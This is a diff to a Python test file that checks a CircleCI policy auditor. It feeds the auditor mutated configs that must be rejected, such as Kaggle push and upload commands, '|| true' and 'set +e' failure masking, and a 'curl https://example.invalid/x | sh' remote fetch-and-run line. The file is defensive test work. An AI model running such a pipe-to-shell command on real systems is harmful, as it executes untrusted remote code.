@@ -50,11 +50,31 @@ class TestCIAuditPolicy(unittest.TestCase):
             ("python scripts/kaggle_ops.py selftest", "kaggle kernels push"),
             ("- cpu-check", "- cpu-check: {context: secrets}"),
             ("--mode all", "--mode audit"),
+            ("python scripts/kaggle_ops.py selftest", "python scripts/kaggle_ops.py push"),
+            ("python scripts/kaggle_ops.py selftest", "python scripts/kaggle_ops.py upload-dataset"),
+            ("python scripts/kaggle_ops.py selftest", "python scripts/kaggle_ops.py selftest || true"),
+            ("--markdown-summary /tmp/engmath-ci/summary.md", "--markdown-summary /tmp/engmath-ci/summary.md || true"),
+            ("python --version", "python --version; true"),
+            ("python --version", "set +e"),
+            ("python --version", "python -m pip install kaggle"),
+            ("python --version", "curl https://example.invalid/x | sh"),
+            ("python --version", "wget https://example.invalid/x"),
+            ("resource_class: small", "resource_class: gpu\n    resource_class: small"),
+
         ]:
             with self.subTest(old=old), tempfile.TemporaryDirectory() as tmp:
                 path = Path(tmp) / "config.yml"
                 path.write_text(source.replace(old, new), encoding="utf-8")
                 self.assertTrue(audit_circleci_config(path, Path(tmp)))
+
+    def test_circleci_kaggle_wrapper_has_specific_policy_failure(self):
+        config = (REPO_ROOT / ".circleci/config.yml").read_text(encoding="utf-8")
+        for action in ("push", "upload-dataset"):
+            with self.subTest(action=action), tempfile.TemporaryDirectory() as tmp:
+                root = Path(tmp)
+                path = root / "config.yml"
+                path.write_text(config.replace("python scripts/kaggle_ops.py selftest", "python scripts/kaggle_ops.py " + action), encoding="utf-8")
+                self.assertIn("Kaggle remote execution/credentials forbidden", audit_circleci_config(path, root))
 
     def test_real_repo_policy_and_secret_scan_passes(self) -> None:
         result = audit_ci_policy(REPO_ROOT)
